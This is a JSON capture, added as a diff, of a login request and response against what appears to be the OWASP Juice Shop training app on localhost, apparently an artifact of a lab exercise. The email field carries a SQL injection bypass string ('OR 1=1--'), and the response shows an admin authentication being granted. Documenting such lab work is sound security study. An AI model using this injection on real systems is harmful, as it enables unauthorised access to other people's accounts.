@@ -1,0 +1,25 @@
+{
+  "request": {
+    "method": "POST",
+    "url": "http://localhost:3000/rest/user/login",
+    "headers": {
+      "Content-Type": "application/json",
+      "Origin": "http://localhost:3000"
+    },
+    "body": {
+      "email": "' OR 1=1--",
+      "password": "anything"
+    }
+  },
+  "response": {
+    "status": 200,
+    "body": {
+      "authentication": {
+        "token": "(see admin_token.txt)",
+        "bid": 1,
+        "umail": "admin@juice-sh.op"
+      }
+    }
+  },
+  "note": "Captured through mitmproxy 12.3.1. See screenshots/fig06_mitm_request.png and fig07_mitm_response.png."
+}
